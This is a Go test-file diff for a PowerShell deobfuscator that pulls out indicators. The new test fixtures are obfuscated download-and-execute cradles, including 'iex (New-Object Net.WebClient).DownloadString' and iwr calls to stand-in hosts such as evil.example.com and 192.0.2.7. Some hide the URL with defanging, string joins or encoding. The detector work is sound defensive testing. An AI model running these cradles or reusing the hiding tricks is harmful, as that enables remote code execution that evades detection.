@@ -437,6 +437,11 @@ func TestEverydayCodeHasNoLayers(t *testing.T) {
 	for _, src := range []string{
 		`if ($x -eq [string]::Empty) { foo }`, `$base='C:\x'; $ext='.txt'; Get-Content "$base$ext"`,
 		`$a = 'x'; $b = "$a"`, `'a','b' -join ','`, `'C:\a'.Replace('\','/')`,
+		`$name='report'; Get-Content "$name.txt"`, `$n='a'; $d='C:\x'; Import-Module "$d\$n.psm1"; & "$d\$n.exe"`,
+		`$d='C:\x'; $f='b.dll'; Join-Path $d $f; Join-Path $d "lib.$f"`, `'C:\a','b.dll' -join '\'`,
+		`$n='app'; $v='1.2.3'; $z="$n-$v.zip"; $n + '.config.json'`, `$ns='System'; "$ns.Net"; $t='WebClient'; "Net.$t"`,
+		`$u='http://example.com/a/'; iwr $u.TrimEnd('/'); iwr $u.ToLower(); Write-Host "get $u"; Write-Host ('from ' + $u)`,
+		`$u='http://example.com/a?b'; $u.Substring(0,18); $h='a.example.com','b'; $h[0]`,
 	} {
 		if r := Run(src, Options{}); len(r.Layers) != 0 {
 			t.Errorf("Run(%q): %s", src, layersOf(r))
@@ -559,6 +564,31 @@ func TestRunBudget(t *testing.T) {
 		n := strings.Count(last(r), strings.Repeat("a", 800))
 		if n < want.least || n > want.most {
 			t.Errorf("MaxSteps %d: %d of 20 scripts folded, want %d to %d", steps, n, want.least, want.most)
+		}
+	}
+}
+
+// TestIndicatorsPutTogether: an indicator no operand shows by itself is
+// hidden, however plain the expression.
+func TestIndicatorsPutTogether(t *testing.T) {
+	for _, tt := range [][3]string{
+		{`$b='http://evil.example.com';$f='/a.ps1';iwr "$b$f" -OutFile x`, "url", "http://evil.example.com/a.ps1"},
+		{`$b='http://evil.example.com';$f='a.ps1';iwr "$b/$f" -OutFile x`, "url", "http://evil.example.com/a.ps1"},
+		{encodedCommandScript(`$s='http://192.0.2.7';$p='/a.ps1';iex (New-Object Net.WebClient).DownloadString($s+$p)`), "url", "http://192.0.2.7/a.ps1"},
+		{`$h='evil.example.com'; iwr "http://$h/a"`, "url", "http://evil.example.com/a"},
+		{`$u='hxxp://evil.example.com/a.ps1'.Replace('hxxp','http'); iwr $u`, "url", "http://evil.example.com/a.ps1"},
+		{`$u='hxxp://evil.example.com/a.ps1'; iwr $u.Replace('hxxp','http')`, "url", "http://evil.example.com/a.ps1"},
+		{`$u='hxxp://evil.example.com/a.ps1' -replace 'hxxp','http'; iwr $u`, "url", "http://evil.example.com/a.ps1"},
+		{`iwr ('http:||evil.example.com|a.ps1'.Replace('|','/'))`, "url", "http://evil.example.com/a.ps1"},
+		{`$ip = '192','0','2','44' -join '.'`, "ipv4", "192.0.2.44"},
+		{`$a='192.0'; $b='2.44'; ping "$a.$b"`, "ipv4", "192.0.2.44"},
+		{`iwr ('evil','example','com' -join '.')`, "domain", "evil.example.com"},
+		{`iwr 'evil[.]example[.]com'.Replace('[.]','.')`, "", ""}, // two arguments
+		{`iwr ('evil[.]example[.]com'.Replace('[.]','.'))`, "domain", "evil.example.com"},
+		{`$l='xevil.example.com','b'; iwr $l[0].Substring(1)`, "domain", "evil.example.com"},
+	} {
+		if r := Run(tt[0], Options{}); tt[1] != "" && !hasIOC(r, tt[1], tt[2]) {
+			t.Errorf("Run(%q)\n%s\n%v lacks %s", tt[0], layersOf(r), r.IOCs, tt[2])
 		}
 	}
 }
